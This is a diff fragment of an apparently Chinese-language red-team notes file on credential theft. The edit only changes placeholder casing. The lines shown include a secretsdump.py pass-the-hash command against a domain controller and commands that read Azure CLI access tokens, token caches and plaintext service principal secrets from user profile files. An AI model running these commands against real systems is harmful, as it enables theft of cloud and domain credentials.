@@ -299,20 +299,20 @@ secretsdump.py 'DOMAIN/<TargetSAM>$@<DC_IP>' -hashes :<NTLM_hash>
 
 ```bash
 # Access Token（明文 JSON）
-type C:\Users\<USER>\.Azure\accessTokens.json
+type C:\Users\<user>\.Azure\accessTokens.json
 # 订阅信息
-type C:\Users\<USER>\.Azure\azureProfile.json
+type C:\Users\<user>\.Azure\azureProfile.json
 # 错误日志中可能包含嵌入的凭据
-dir C:\Users\<USER>\.Azure\ErrorRecords\
+dir C:\Users\<user>\.Azure\ErrorRecords\
 ```
 
 ### Azure PowerShell 凭据
 
 ```bash
 # Token 缓存
-C:\Users\<USER>\.Azure\TokenCache.dat
+C:\Users\<user>\.Azure\TokenCache.dat
 # Service Principal Secret（明文）
-type C:\Users\<USER>\.Azure\AzureRmContext.json
+type C:\Users\<user>\.Azure\AzureRmContext.json
 ```
 
 ### 进程内存中的 JWT Token
